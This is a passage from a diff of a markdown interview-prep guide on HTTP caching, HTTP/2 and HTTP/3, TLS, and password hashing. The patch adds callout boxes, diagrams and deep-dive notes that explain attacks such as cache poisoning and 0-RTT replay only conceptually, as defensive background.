+ {"from":"CDN edge","to":"Browser","label":"200 HIT, Age: 120","why":"…so the origin is not contacted at all. The Age header says how long it has sat in cache."}]}
+```
+
 ## The standard strategy for web apps
 
-- HTML: `Cache-Control: no-cache` so users always get the latest entry point (cheap 304s when unchanged).
-- Static assets with content hashes in the filename (`app.3f9a1c.js`): `Cache-Control: public, max-age=31536000, immutable`. When the code changes, the filename changes, so the cache never needs invalidating. This is cache busting.
-- Personal API responses: `private` with short max-age or `no-cache`; secrets and banking pages: `no-store`.
+> [!KEY]
+> - HTML: `Cache-Control: no-cache` so users always get the latest entry point (cheap 304s when unchanged).
+> - Static assets with content hashes in the filename (`app.3f9a1c.js`): `Cache-Control: public, max-age=31536000, immutable`. When the code changes, the filename changes, so the cache never needs invalidating. This is cache busting.
+> - Personal API responses: `private` with short max-age or `no-cache`; secrets and banking pages: `no-store`.
 
 ## Vary
 
@@ -1294,14 +1909,34 @@ A CDN is a network of shared caches (edges) close to users. Key ideas:
 
 ## Pitfalls
 
-- Caching personalised responses in a shared cache (marked `public`, or missing `private`), leaking one user's data to another. This has caused real incidents.
-- Long max-age on un-fingerprinted URLs: users get stuck with old JS for days.
-- Confusing `no-cache` with `no-store`.
-- Forgetting `Vary`, so a CDN serves a brotli body to a client that cannot decode it.
+> [!PITFALL] Leaking personal data through a shared cache
+> Caching personalised responses in a shared cache (marked `public`, or missing `private`), leaking one user's data to another. This has caused real incidents.
+
+> [!PITFALL] Stuck on old JS
+> Long max-age on un-fingerprinted URLs: users get stuck with old JS for days.
+
+> [!PITFALL] no-cache vs no-store
+> Confusing `no-cache` with `no-store`.
+
+> [!PITFALL] Missing Vary
+> Forgetting `Vary`, so a CDN serves a brotli body to a client that cannot decode it.
+
+> [!DEEP] What CDN engineers worry about
+> - **Heuristic freshness**: with no `max-age` or `Expires`, caches may guess, typically 10% of the time since `Last-Modified` (RFC 9111). A file last changed a year ago can silently be cached for ~5 weeks. Always set explicit `Cache-Control`.
+> - **Stampedes**: when a hot object expires, thousands of simultaneous misses can hit the origin. CDNs use request collapsing (one fetch, many waiters), `stale-while-revalidate`, and `stale-if-error` (serve stale when the origin is failing) to protect it.
+> - **Cache poisoning**: if a response depends on an unkeyed header (say `X-Forwarded-Host` reflected into a script URL), an attacker can get a malicious variant cached for everyone (Kettle, "Practical Web Cache Poisoning", 2018). Rule: anything that changes the response must be in the cache key or `Vary`.
+> - **Web cache deception** (Omer Gil, 2017): tricking a CDN into caching `/account/profile.php/x.css` because it "looks static", exposing private data. Cache by `Content-Type`/`Cache-Control`, not by extension.
+> - **Tag-based purge**: Fastly's surrogate keys and Cloudflare cache tags let you purge "every page that shows product 42" in one call, which is what makes CDN caching of dynamic pages practical. `Surrogate-Control` / `CDN-Cache-Control` headers target CDNs separately from browsers.
 
 ### Interview angle
 
-Asked directly ("how does browser caching work?", "ETag vs Last-Modified") and inside system design ("how will you serve static assets?"). The strong answer combines fingerprinted assets with long immutable max-age, `no-cache` HTML, a CDN with a sensible cache key, and ETags for APIs.
+> [!INTERVIEW]
+> Asked directly ("how does browser caching work?", "ETag vs Last-Modified") and inside system design ("how will you serve static assets?"). The strong answer combines fingerprinted assets with long immutable max-age, `no-cache` HTML, a CDN with a sensible cache key, and ETags for APIs.
+
+> [!REMEMBER]
+> - Fresh → serve with no network; stale → conditional request → 304 (no body) or 200.
+> - `no-cache` = revalidate every time; `no-store` = never store; `private` = browser only.
+> - Fingerprinted filenames + `max-age=31536000, immutable`; HTML gets `no-cache`.
 
 ### Check yourself
 - What is the difference between no-cache and no-store? :: no-cache allows storing but requires revalidation before each use; no-store forbids storing at all.
@@ -1323,11 +1958,22 @@ Asked directly ("how does browser caching work?", "ETag vs Last-Modified") and i
 # HTTP/2 and HTTP/3 (QUIC)
 <!-- mins: 11 | tags: networks, http2, http3, quic -->
 
+> [!TLDR]
+> HTTP/2 kept HTTP's meaning but changed the wire: binary frames, many multiplexed streams on one TCP connection, and HPACK header compression. That cured HTTP-level head-of-line blocking but not TCP's: one lost packet still stalls every stream. HTTP/3 runs on QUIC over UDP, with per-stream reliability, a combined 1-RTT transport+TLS handshake, 0-RTT resumption, and connection migration.
+
 ## The problem
 
 A modern page loads 50 to 200 resources. HTTP/1.1 handles one request at a time per connection, so browsers open about 6 connections per origin and requests still queue. Each connection pays its own handshakes and slow start, and headers (cookies, user agent) are resent uncompressed on every request, often 500 bytes to 2 KB each.
 
-HTTP/2 (2015) fixes the HTTP-level problems. HTTP/3 (2022) fixes the TCP-level ones.
+> [!KEY]
+> HTTP/2 (2015) fixes the HTTP-level problems. HTTP/3 (2022) fixes the TCP-level ones.
+
+```diagram
+{"type":"compare","title":"Three generations of HTTP","cols":[
+ {"title":"HTTP/1.1","points":["Text over TCP","One request at a time per connection","~6 connections per origin","Headers resent in full"],"verdict":"HTTP + TCP HOL blocking"},
+ {"title":"HTTP/2","points":["Binary frames over TCP","Many streams, one connection","HPACK compression","One loss stalls all streams"],"verdict":"TCP HOL blocking only"},
+ {"title":"HTTP/3","points":["QUIC over UDP","Independent streams","1-RTT setup, 0-RTT resume","Survives IP changes"],"verdict":"No HOL across streams","hl":true}]}
+```
 
 ## HTTP/2: same semantics, new wire format
 
@@ -1347,7 +1993,13 @@ TCP connection:
  H = HEADERS frame, D = DATA frame, s = stream ID
 ```
 
-A slow response no longer blocks others at the HTTP level, so one connection per origin is enough. That means one handshake, one warmed-up congestion window, and no need for domain sharding (which actually hurts in HTTP/2).
+```diagram
+{"type":"array","title":"Frames of three streams interleaved on one connection","rows":[{"label":"wire","cells":["H1","H3","D3","D1","H5","D1","D5","D3"],"hl":[0,3,5],"indices":false}],
+ "caption":"Highlighted: stream 1's frames. No stream waits for another stream's response to finish."}
+```
+
+> [!KEY]
+> A slow response no longer blocks others at the HTTP level, so one connection per origin is enough. That means one handshake, one warmed-up congestion window, and no need for domain sharding (which actually hurts in HTTP/2).
 
 A client can cancel a single stream with RST_STREAM without closing the connection. Each stream also has its own flow-control window.
 
@@ -1359,7 +2011,8 @@ Headers are highly repetitive across requests. HPACK compresses them with:
 - A dynamic table per connection: headers sent once can later be referenced by index. The second request's 400-byte cookie costs one or two bytes.
 - Huffman coding for literal strings.
 
-Generic gzip of headers was not used because of the CRIME attack: compression ratios leaked secrets like cookies. HPACK is designed to resist that.
+> [!WHY] Why not just gzip the headers?
+> Generic gzip of headers was not used because of the CRIME attack (2012): compression ratios leaked secrets like cookies. HPACK is designed to resist that.
 
 HTTP/2 also introduced pseudo-headers (`:method`, `:path`, `:scheme`, `:authority`, `:status`) replacing the request and status lines.
 
@@ -1375,7 +2028,24 @@ Browsers only use HTTP/2 over TLS, negotiated via ALPN (`h2`). It is also the tr
 
 All HTTP/2 streams share one TCP byte stream. One lost packet stalls every stream until it is retransmitted. On lossy mobile networks, HTTP/2 can perform worse than HTTP/1.1 with 6 connections, because a loss now blocks everything instead of one-sixth of the traffic.
 
-Fixing this inside TCP is impractical: TCP is implemented in OS kernels and inspected by middleboxes everywhere, so changes take a decade to deploy.
+```diagram
+{"type":"timeline","title":"One lost packet (stream 1's data), RTT = 50 ms","lanes":["H2 s1","H2 s2","H3 s1","H3 s2"],"unit":"ms","max":80,"tick":10,"spans":[
+ {"lane":"H2 s1","start":0,"end":10,"label":"data","kind":"work"},
+ {"lane":"H2 s1","start":10,"end":60,"label":"lost, resend","kind":"bubble"},
+ {"lane":"H2 s1","start":60,"end":80,"label":"data","kind":"work"},
+ {"lane":"H2 s2","start":0,"end":10,"label":"data","kind":"work"},
+ {"lane":"H2 s2","start":10,"end":60,"label":"held by TCP (HOL)","kind":"bubble","hl":true},
+ {"lane":"H2 s2","start":60,"end":80,"label":"data","kind":"work"},
+ {"lane":"H3 s1","start":0,"end":10,"label":"data","kind":"work"},
+ {"lane":"H3 s1","start":10,"end":60,"label":"lost, resend","kind":"bubble"},
+ {"lane":"H3 s1","start":60,"end":80,"label":"data","kind":"work"},
+ {"lane":"H3 s2","start":0,"end":80,"label":"keeps flowing","kind":"work","hl":true}],
+ "markers":[{"at":10,"label":"loss"},{"at":60,"label":"retransmit arrives"}],
+ "caption":"Under HTTP/2 stream 2's bytes have arrived but TCP will not release them; QUIC delivers them at once."}
+```
+
+> [!KEY] Why not fix TCP?
+> Fixing this inside TCP is impractical: TCP is implemented in OS kernels and inspected by middleboxes everywhere, so changes take a decade to deploy.
 
 ## QUIC and HTTP/3
 
@@ -1403,7 +2073,8 @@ How does a browser know a server supports HTTP/3? The server advertises it over 
 
 ## 0-RTT caveat
 
-0-RTT data can be replayed by an attacker who captures and resends it. Servers must only accept idempotent requests (like GET) in 0-RTT, or use replay protection.
+> [!PITFALL] 0-RTT can be replayed
+> 0-RTT data can be replayed by an attacker who captures and resends it. Servers must only accept idempotent requests (like GET) in 0-RTT, or use replay protection.
 
 ## Comparison
 
@@ -1425,13 +2096,33 @@ How does a browser know a server supports HTTP/3? The server advertises it over 
 
 ## Pitfalls
 
-- Saying HTTP/2 removes all head-of-line blocking. It removes it at the HTTP layer only.
-- Saying HTTP/3 is "unreliable because UDP". QUIC is fully reliable; UDP is just the envelope.
-- Keeping HTTP/1.1-era hacks (domain sharding, sprite sheets, inlining everything) under HTTP/2; they can hurt.
+> [!PITFALL] "HTTP/2 removed HOL blocking"
+> Saying HTTP/2 removes all head-of-line blocking. It removes it at the HTTP layer only.
+
+> [!PITFALL] "HTTP/3 is unreliable because UDP"
+> QUIC is fully reliable; UDP is just the envelope.
+
+> [!PITFALL] Old hacks
+> Keeping HTTP/1.1-era hacks (domain sharding, sprite sheets, inlining everything) under HTTP/2; they can hurt.
+
+> [!DEEP] HPACK internals, QUIC connection IDs, and 0-RTT replay
+> **HPACK (RFC 7541).** Each side keeps a dynamic table (default 4096 bytes, set by `SETTINGS_HEADER_TABLE_SIZE`) that behaves as a FIFO: new entries go in at the front and the oldest are evicted when the size limit is exceeded (entry size = name + value + 32 bytes). A header is sent as (a) an index into the static (61 entries) or dynamic table, (b) a literal that is added to the table, (c) a literal not added, or (d) a never-indexed literal, which intermediaries must never compress, used for secrets like short cookies or auth tokens so compression ratios cannot leak them. Because the decoder must apply updates in order, HPACK needs in-order delivery, which is exactly why HTTP/3 needed QPACK: QPACK sends table updates on a separate unidirectional stream and lets a request block only if it references an entry not yet received.
+>
+> **QUIC connection IDs (RFC 9000).** Each endpoint picks the IDs the *peer* should put on packets. Because routing is by connection ID, not 5-tuple, a client that changes IP can continue after path validation (PATH_CHALLENGE/RESPONSE). To stop observers from linking the old and new paths, the client switches to a fresh connection ID on migration. Load balancers can route by encoding a server ID inside the connection ID (the QUIC-LB draft), so the packets of a migrated connection still reach the right backend.
+>
+> **0-RTT replay.** A resumed client encrypts early data with a key derived from a previous session's resumption secret; there is no fresh server input yet, so an attacker can capture the first flight and resend it, possibly to another server in the cluster. Mitigations (RFC 8446 section 8): single-use session tickets, a strike register of seen ClientHellos within a time window, and application rules: only idempotent requests, with an `Early-Data: 1` header from the CDN so the origin can reply `425 Too Early`. Early data also lacks forward secrecy against compromise of the ticket key.
+>
+> **HTTP/2 Rapid Reset (CVE-2023-44487).** Attackers opened streams and immediately cancelled them with RST_STREAM, so a server did the work for each request without the client ever hitting the concurrent-stream limit; Google, Cloudflare and AWS saw record DDoS peaks (Google reported 398 million requests per second). Fixes count resets against per-connection budgets.
 
 ### Interview angle
 
-Typical: "what did HTTP/2 improve?", "why HTTP/3 over UDP?", "what is head-of-line blocking?". Tell it as a story: HTTP/1.1 had HTTP-level HOL, HTTP/2 multiplexed but hit TCP-level HOL, QUIC moved streams into the transport.
+> [!INTERVIEW]
+> Typical: "what did HTTP/2 improve?", "why HTTP/3 over UDP?", "what is head-of-line blocking?". Tell it as a story: HTTP/1.1 had HTTP-level HOL, HTTP/2 multiplexed but hit TCP-level HOL, QUIC moved streams into the transport.
+
+> [!REMEMBER]
+> - HTTP/2: binary frames, multiplexed streams on one TCP connection, HPACK; still TCP HOL.
+> - HTTP/3 = HTTP over QUIC over UDP: per-stream reliability, 1-RTT (0-RTT resume), connection IDs.
+> - 0-RTT is replayable: only idempotent requests.
 
 ### Check yourself
 - What is multiplexing in HTTP/2? :: Many concurrent request-response streams interleaved as frames over a single TCP connection.
@@ -1452,6 +2143,9 @@ Typical: "what did HTTP/2 improve?", "why HTTP/3 over UDP?", "what is head-of-li
 # TLS and HTTPS
 <!-- mins: 13 | tags: networks, tls, https, crypto, certificates -->
 
+> [!TLDR]
+> TLS gives confidentiality, integrity and server authentication. It uses ephemeral Diffie-Hellman (ECDHE) to agree on a secret without sending it, a certificate chain to a trusted root CA plus a signature to prove who the server is, and fast symmetric AEAD ciphers for the actual data. TLS 1.3 does all this in 1 RTT, with forward secrecy mandatory.
+
 ## The problem
 
 Plain HTTP is readable and modifiable by anyone on the path: the cafe Wi-Fi, your ISP, any router. TLS provides three guarantees:
@@ -1468,15 +2162,26 @@ Symmetric: one shared key both encrypts and decrypts. Fast (AES runs at gigabyte
 
 Asymmetric (public-key): a key pair. Data encrypted with the public key can only be decrypted with the private key, and a signature made with the private key can be verified by anyone with the public key. Examples: RSA, ECDSA, Ed25519. Problem: roughly 100 to 1000 times slower.
 
-TLS uses both: asymmetric crypto to authenticate and agree on keys, then symmetric crypto for all the actual data.
+> [!KEY] Hybrid crypto
+> TLS uses both: asymmetric crypto to authenticate and agree on keys, then symmetric crypto for all the actual data.
 
 ## Key exchange: Diffie-Hellman intuition
 
-Paint-mixing analogy: both parties start with a public common colour. Each adds a secret colour and sends the mix. Each then adds their own secret to the other's mix. Both end with the same final colour; an eavesdropper who saw only the two mixes cannot unmix them.
+> [!ANALOGY] Mixing paint
+> Both parties start with a public common colour. Each adds a secret colour and sends the mix. Each then adds their own secret to the other's mix. Both end with the same final colour; an eavesdropper who saw only the two mixes cannot unmix them.
+
+In numbers (classic finite-field form): public values \( g \) and \( p \); Alice picks secret \( a \), Bob picks secret \( b \).
+
+$$
+A = g^a \bmod p, \quad B = g^b \bmod p, \quad B^a \bmod p = A^b \bmod p = g^{ab} \bmod p
+$$
+
+Alice sends \( A \), Bob sends \( B \); each raises the other's value to their own secret and both get \( g^{ab} \bmod p \). Recovering \( a \) from \( A \) is the discrete logarithm problem, believed infeasible for large parameters. ECDHE does the same with points on an elliptic curve (e.g. X25519), giving equal security with much smaller keys.
 
 TLS uses elliptic-curve Diffie-Hellman with fresh (ephemeral) keys per connection: ECDHE. Neither side ever sends the shared secret.
 
-But DH alone does not prove who you are talking to: a man-in-the-middle could do a separate DH with each side. That is what certificates solve.
+> [!PITFALL] DH alone is not enough
+> DH alone does not prove who you are talking to: a man-in-the-middle could do a separate DH with each side. That is what certificates solve.
 
 ## Certificates and certificate authorities
 
@@ -1492,6 +2197,16 @@ Intermediate CA
 Leaf certificate for www.example.com (sent by the server)
 ```
 
+```diagram
+{"type":"stack","title":"Chain of trust","layers":[
+ {"label":"Root CA","sub":"in trust store","tag":"trust"},
+ {"label":"Intermediate CA","sub":"signed by root","tag":"sent"},
+ {"label":"Leaf: www.example.com","sub":"signed by intermediate","tag":"sent","hl":true},
+ {"label":"CertificateVerify","sub":"signed with leaf key","tag":"proof"}],
+ "side":[{"label":"Server sends","from":1,"to":3}],
+ "caption":"The browser walks signatures up to a root it already trusts; the live signature proves the server holds the leaf's key."}
+```
+
 The server sends its leaf plus intermediates. The browser checks:
 
 1. Each signature in the chain verifies, ending at a trusted root.
@@ -1499,7 +2214,8 @@ The server sends its leaf plus intermediates. The browser checks:
 3. The current date is within the validity period.
 4. The certificate is not revoked (OCSP, CRLs, or OCSP stapling where the server attaches a fresh signed status).
 
-Crucially, the certificate is public; anyone can send it. What proves identity is that the server can sign with the matching private key during the handshake.
+> [!KEY] The certificate is public; the signature is the proof
+> Crucially, the certificate is public; anyone can send it. What proves identity is that the server can sign with the matching private key during the handshake.
 
 Roots sign intermediates rather than leaves directly so the root's private key can stay offline. CAs verify domain control (e.g. via ACME challenges, as Let's Encrypt does) before issuing.
 
@@ -1526,6 +2242,18 @@ Finished                         --------->
 Application data (HTTP request)  <-------->  Application data
 ```
 
+```diagram
+{"type":"sequence","title":"TLS 1.3 full handshake (1 RTT)","actors":["Client","Server"],"gap":270,"reveal":true,"messages":[
+ {"from":"Client","to":"Server","label":"ClientHello: key_share, SNI, ALPN","why":"The client guesses the key-exchange group (e.g. X25519) and sends its ephemeral public key up front. That guess is what saves a round trip versus TLS 1.2."},
+ {"from":"Server","to":"Client","label":"ServerHello: key_share","why":"The server sends its ephemeral public key. Both sides now compute the same ECDHE secret and derive handshake keys with HKDF."},
+ {"divider":"everything below is encrypted"},
+ {"from":"Server","to":"Client","label":"EncryptedExtensions, Certificate","why":"ALPN choice (h2) and the certificate chain, now hidden from eavesdroppers."},
+ {"from":"Server","to":"Client","label":"CertificateVerify, Finished","hl":true,"why":"A signature over the whole transcript with the leaf's private key proves identity and that nobody altered the hello messages."},
+ {"from":"Client","to":"Client","label":"verify chain, name, sig","why":"Walk the chain to a trusted root, match the hostname to a SAN, check dates and revocation, check the signature."},
+ {"from":"Client","to":"Server","label":"Finished + GET /","why":"The client's Finished confirms its keys; the HTTP request rides in the same flight. 1 RTT total."},
+ {"from":"Server","to":"Client","label":"NewSessionTicket, 200 OK","style":"dashed","why":"The server may issue resumption tickets for a later PSK (and optionally 0-RTT) handshake."}]}
+```
+
 Why each piece exists:
 
 - The key shares give both sides the same secret without transmitting it (ECDHE). Keys for the session are derived from it with HKDF.
@@ -1542,7 +2270,8 @@ Static RSA key exchange, CBC-mode ciphers, RC4, SHA-1, compression, and renegoti
 
 With old static RSA key exchange, the client encrypted the session secret with the server's long-term public key. If that private key leaked years later, an attacker who had recorded traffic could decrypt all of it.
 
-With ephemeral DH, each session's keys come from throwaway DH keys that are deleted afterwards. The long-term key only signs; it never decrypts. Stealing it later does not reveal past sessions. TLS 1.3 makes forward secrecy mandatory.
+> [!KEY]
+> With ephemeral DH, each session's keys come from throwaway DH keys that are deleted afterwards. The long-term key only signs; it never decrypts. Stealing it later does not reveal past sessions. TLS 1.3 makes forward secrecy mandatory.
 
 ## mTLS
 
@@ -1558,13 +2287,31 @@ It hides paths, query strings, headers, cookies, and bodies.
 
 ## Pitfalls
 
-- "HTTPS encrypts with the server's public key." Not in TLS 1.3: the public key is used to verify a signature; bulk data uses symmetric keys from ECDHE.
-- "A padlock means the site is trustworthy." It only means the connection is to whoever controls that domain; phishing sites have valid certificates too.
-- Disabling certificate verification in code (`verify=False`) to fix an error. That removes authentication entirely and allows MITM.
+> [!PITFALL] "HTTPS encrypts with the server's public key"
+> Not in TLS 1.3: the public key is used to verify a signature; bulk data uses symmetric keys from ECDHE.
+
+> [!PITFALL] "A padlock means the site is trustworthy"
+> It only means the connection is to whoever controls that domain; phishing sites have valid certificates too.
+
+> [!PITFALL] verify=False
+> Disabling certificate verification in code (`verify=False`) to fix an error. That removes authentication entirely and allows MITM.
+
+> [!DEEP] Resumption, ECH, Certificate Transparency, and post-quantum TLS
+> - **Session resumption**: after a handshake the server sends a NewSessionTicket; a returning client offers it as a pre-shared key (PSK). In `psk_dhe_ke` mode a fresh ECDHE still runs, preserving forward secrecy; in `psk_ke` mode it does not. Stateless tickets are encrypted with a server-side ticket key shared across the fleet; if that key is long-lived and leaks, recorded resumed sessions can be decrypted, so operators rotate ticket keys every few hours. Resumption skips certificate verification and signing, saving CPU, and enables 0-RTT early data (replayable).
+> - **Encrypted Client Hello (ECH)**: the real SNI is encrypted under a public key published in the site's DNS HTTPS record, and an outer ClientHello names only the provider (e.g. a CDN). This closes the last big plaintext leak in the handshake; it is being deployed by Cloudflare, Chrome and Firefox.
+> - **Certificate Transparency (RFC 6962)**: CAs must log every certificate in public append-only Merkle-tree logs, and browsers require signed timestamps (SCTs) from logs. Mis-issuance (e.g. the 2011 DigiNotar compromise, Symantec's 2015-2017 failures) becomes detectable; you can monitor logs for certificates issued for your domains.
+> - **Revocation reality**: OCSP leaks browsing to the CA and soft-fails when unreachable, so browsers mostly rely on pushed revocation lists (CRLSets, CRLite) and short-lived certificates. Let's Encrypt shut down its OCSP service in 2025, and the CA/Browser Forum voted in 2025 to cut maximum certificate lifetimes in steps to 47 days by 2029, which makes automation (ACME) mandatory in practice.
+> - **Post-quantum**: "harvest now, decrypt later" threatens recorded ECDHE traffic once large quantum computers exist. Chrome, Firefox and Cloudflare already negotiate hybrid X25519 + ML-KEM-768 (NIST FIPS 203, 2024) key exchange, which stays secure if either half holds. Signatures (certificates) are harder because post-quantum signatures are large.
 
 ### Interview angle
 
-"How does HTTPS work?" Explain the three goals, the hybrid crypto idea, certificates and chain of trust, then the TLS 1.3 handshake. Common follow-ups: forward secrecy, what a MITM would need to succeed (a certificate trusted by your device for that domain), TLS termination at load balancers, and mTLS for microservices.
+> [!INTERVIEW]
+> "How does HTTPS work?" Explain the three goals, the hybrid crypto idea, certificates and chain of trust, then the TLS 1.3 handshake. Common follow-ups: forward secrecy, what a MITM would need to succeed (a certificate trusted by your device for that domain), TLS termination at load balancers, and mTLS for microservices.
+
+> [!REMEMBER]
+> - ECDHE agrees on a secret without sending it; certificates + CertificateVerify prove identity.
+> - Browser checks: chain to trusted root, hostname in SAN, dates, revocation.
+> - TLS 1.3: 1 RTT, forward secrecy mandatory, 0-RTT resumption is replayable.
 
 ### Check yourself
 - Why does TLS use both asymmetric and symmetric crypto? :: Asymmetric solves authentication and key agreement but is slow; symmetric is fast for bulk data once a shared key exists.
@@ -1586,9 +2333,19 @@ It hides paths, query strings, headers, cookies, and bodies.
 # Hashing vs encryption vs encoding, and password storage
 <!-- mins: 9 | tags: security, hashing, encryption, passwords, bcrypt -->
 
+> [!TLDR]
+> Encoding (Base64) changes format and hides nothing; encryption (AES) hides data and is reversible with a key; hashing (SHA-256) is a one-way fingerprint. Passwords must be hashed, never encrypted, with a slow, salted, preferably memory-hard function (Argon2id or bcrypt) so a leaked database costs attackers years instead of hours.
+
 ## The problem
 
 These three words are confused constantly, and the confusion leads to real breaches: passwords "encrypted" with a key stored next to them, or tokens "protected" with Base64. Each solves a different problem.
+
+```diagram
+{"type":"compare","title":"Three different jobs","cols":[
+ {"title":"Encoding","points":["Base64, URL, UTF-8","No key","Anyone can reverse it"],"verdict":"Format, not security"},
+ {"title":"Encryption","points":["AES-GCM, RSA","Needs a key","Key holders reverse it"],"verdict":"Confidentiality"},
+ {"title":"Hashing","points":["SHA-256, Argon2id","No key (HMAC adds one)","Cannot be reversed"],"verdict":"Integrity, verification","hl":true}]}
+```
 
 ## Encoding: representation, not security
 
@@ -1598,7 +2355,8 @@ Encoding converts data into another format so it can travel safely through a sys
 - URL encoding: `a b&c` becomes `a%20b%26c`.
 - UTF-8: Unicode characters to bytes.
 
-Rule: encoding never provides confidentiality.
+> [!KEY]
+> Encoding never provides confidentiality.
 
 ## Encryption: confidentiality, reversible with a key
 
@@ -1616,7 +2374,8 @@ A hash function maps input of any size to a fixed-size output (SHA-256 gives 256
 
 A one-bit input change flips about half the output bits (avalanche effect).
 
-MD5 and SHA-1 are broken for collision resistance; do not use them for security. Use SHA-256 or SHA-3.
+> [!PITFALL] Broken hashes
+> MD5 and SHA-1 are broken for collision resistance; do not use them for security. Use SHA-256 or SHA-3.
 
 Uses: integrity checks (file downloads, Git object IDs), content addressing and cache keys, deduplication, signatures (sign the hash). Non-cryptographic hashes (MurmurHash, xxHash) are fast and fine for hash tables and sharding, but not for security.
 
@@ -1635,9 +2394,20 @@ HMAC combines a secret key with a hash (HMAC-SHA256) to produce a message authen
 
 You never need the user's password back; you only need to check whether a login attempt matches. So passwords are hashed, not encrypted. But a plain SHA-256 of the password is still badly wrong.
 
-Why fast hashes fail: a GPU computes billions of SHA-256 hashes per second. After a database leak, an attacker hashes every word in leaked-password lists and every short combination, cracking most real passwords within hours.
+> [!WHY] Why fast hashes fail
+> A GPU computes billions of SHA-256 hashes per second. After a database leak, an attacker hashes every word in leaked-password lists and every short combination, cracking most real passwords within hours.
 
-Why salts are needed: without a salt, identical passwords give identical hashes, so one crack reveals every user with that password, and precomputed tables (rainbow tables) work. A salt is a random value (16 bytes or more) generated per user and stored next to the hash: `hash = H(salt + password)`. Salts are not secret; their job is to make every hash unique so precomputation and batch cracking fail.
+```diagram
+{"type":"bars","title":"Guesses per second on one high-end GPU (approx., hashcat)","unit":"/s","log":true,"items":[
+ {"label":"MD5","value":150000000000},
+ {"label":"SHA-256","value":20000000000},
+ {"label":"bcrypt, cost 12","value":1500,"hl":true},
+ {"label":"Argon2id","value":1000}],
+ "caption":"A slow hash turns 'hours to crack' into 'centuries': about 10 million times fewer guesses than SHA-256."}
+```
+
+> [!KEY] Why salts are needed
+> Without a salt, identical passwords give identical hashes, so one crack reveals every user with that password, and precomputed tables (rainbow tables) work. A salt is a random value (16 bytes or more) generated per user and stored next to the hash: `hash = H(salt + password)`. Salts are not secret; their job is to make every hash unique so precomputation and batch cracking fail.
 
 Why slow hashes are needed: use a deliberately expensive, tunable password hashing function:
 
@@ -1668,6 +2438,17 @@ ok = bcrypt.checkpw(b"hunter2", stored)  # re-hashes with the embedded salt and 
 
 Raising the cost later is simple: when a user logs in successfully, rehash with the new cost.
 
+```diagram
+{"type":"flow","title":"Sign-up and login with a password hash","gap":[165,90],"nodes":[
+ {"id":"p","label":"password","kind":"actor","col":0,"row":0},
+ {"id":"s","label":"random salt","sub":"16 B, per user","col":0,"row":1},
+ {"id":"h","label":"Argon2id / bcrypt","sub":"slow, tuned cost","col":1,"row":0.5,"hl":true},
+ {"id":"db","label":"users table","sub":"salt + cost + hash","kind":"store","col":2,"row":0.5},
+ {"id":"cmp","label":"constant-time compare","col":2,"row":1.6}],
+ "edges":[{"from":"p","to":"h"},{"from":"s","to":"h"},{"from":"h","to":"db","label":"store"},{"from":"db","to":"cmp","label":"login: recompute with stored salt","style":"dashed"}],
+ "caption":"The server never stores or needs the password itself, only enough to recompute and compare."}
+```
+
 ## Extra layers
 
 - Pepper: a secret added to all passwords, stored outside the database (e.g. in a KMS). A database-only leak is then not enough to start cracking.
@@ -1676,14 +2457,34 @@ Raising the cost later is simple: when a user logs in successfully, rehash with 
 
 ## Pitfalls
 
-- "We encrypt passwords." If they can be decrypted, a key leak exposes all of them.
-- Using a single global salt, or the username as salt.
-- Calling Base64 "encryption".
-- Rolling your own crypto. Use vetted libraries.
+> [!PITFALL] "We encrypt passwords"
+> If they can be decrypted, a key leak exposes all of them.
+
+> [!PITFALL] Bad salts
+> Using a single global salt, or the username as salt.
+
+> [!PITFALL] Base64 is not encryption
+> Calling Base64 "encryption".
+
+> [!PITFALL] Home-made crypto
+> Rolling your own crypto. Use vetted libraries.
+
+> [!DEEP] Sharp edges experts know
+> - **Length extension**: SHA-256 and SHA-1 (Merkle-Damgård) let anyone who knows `H(key || msg)` and the length compute `H(key || msg || padding || extra)` without the key. That is why MAC = `H(key || msg)` is broken and HMAC (two nested keyed hashes) exists. SHA-3 and BLAKE2/3 are not vulnerable.
+> - **bcrypt's 72-byte limit**: input beyond 72 bytes is ignored. In 2024 Okta disclosed that its cache key was bcrypt(userId + username + password); with usernames of 52+ characters the password fell outside the 72 bytes, so any password matched a cached entry. Never feed long concatenations to bcrypt; if you pre-hash, base64-encode the digest to avoid NUL bytes.
+> - **Parameters**: OWASP's current guidance is Argon2id with 19 MiB memory, 2 iterations, parallelism 1 (or equivalent trade-offs), bcrypt cost ≥ 10, PBKDF2-HMAC-SHA256 with 600,000 iterations.
+> - **Real collisions**: SHAttered (Google + CWI, 2017) produced two different PDFs with the same SHA-1; Flame malware (2012) forged a Microsoft code-signing certificate using an MD5 chosen-prefix collision. Git moved to hardened SHA-1 and is migrating to SHA-256.
+> - **Password hashing vs KDF**: Argon2id, scrypt and PBKDF2 are also key derivation functions (turn a password into an encryption key, e.g. for disk encryption); HKDF is a different tool that expands an already-strong secret (as TLS does) and must never be used on passwords.
 
 ### Interview angle
 
-Asked as "how would you store passwords?" or "difference between hashing and encryption?". A full answer: salted, slow, memory-hard hash (Argon2id or bcrypt) with tuned cost, unique salt per user, optional pepper, constant-time compare, plus rate limiting.
+> [!INTERVIEW]
+> Asked as "how would you store passwords?" or "difference between hashing and encryption?". A full answer: salted, slow, memory-hard hash (Argon2id or bcrypt) with tuned cost, unique salt per user, optional pepper, constant-time compare, plus rate limiting.
+
+> [!REMEMBER]
+> - Encoding = format; encryption = reversible with a key; hashing = one-way.
+> - Passwords: unique random salt + slow, memory-hard hash (Argon2id/bcrypt), never encryption.
+> - HMAC (keyed hash) proves who sent a message; MD5/SHA-1 are broken for security.
 
 ### Check yourself
 - When should data be encrypted rather than hashed? :: When you need the original value back later (e.g. a stored third-party API key); hash when you only need to verify.
@@ -1705,9 +2506,28 @@ Asked as "how would you store passwords?" or "difference between hashing and enc
 # Real-time communication: polling, long polling, SSE, WebSockets, WebRTC
 <!-- mins: 11 | tags: networks, websockets, sse, polling, webrtc, real-time -->
 
+> [!TLDR]
+> To push data from server to client you can poll (simple, wasteful), long-poll (held requests), stream with Server-Sent Events (one-way over plain HTTP, auto-reconnect), or upgrade to WebSockets (full duplex, low overhead, stateful to scale). WebRTC is for peer-to-peer media and data, using STUN/TURN to cross NATs. Pick the simplest one that meets the direction and latency you need.
+
 ## The problem
 
 HTTP is request-response: the client asks, the server answers. But chat messages, live scores, notifications, and collaborative editors need the server to push data the moment it happens. Several techniques exist, each trading simplicity against latency and efficiency.
+
+```diagram
+{"type":"timeline","width":430,"title":"Two server events (at 7 s and 19 s): when does the client see them?","lanes":["Short poll","Long poll","SSE / WS"],"unit":"s","max":30,"tick":5,"spans":[
+ {"lane":"Short poll","start":0,"end":0.6,"label":"","kind":"comm"},
+ {"lane":"Short poll","start":5,"end":5.6,"label":"","kind":"comm"},
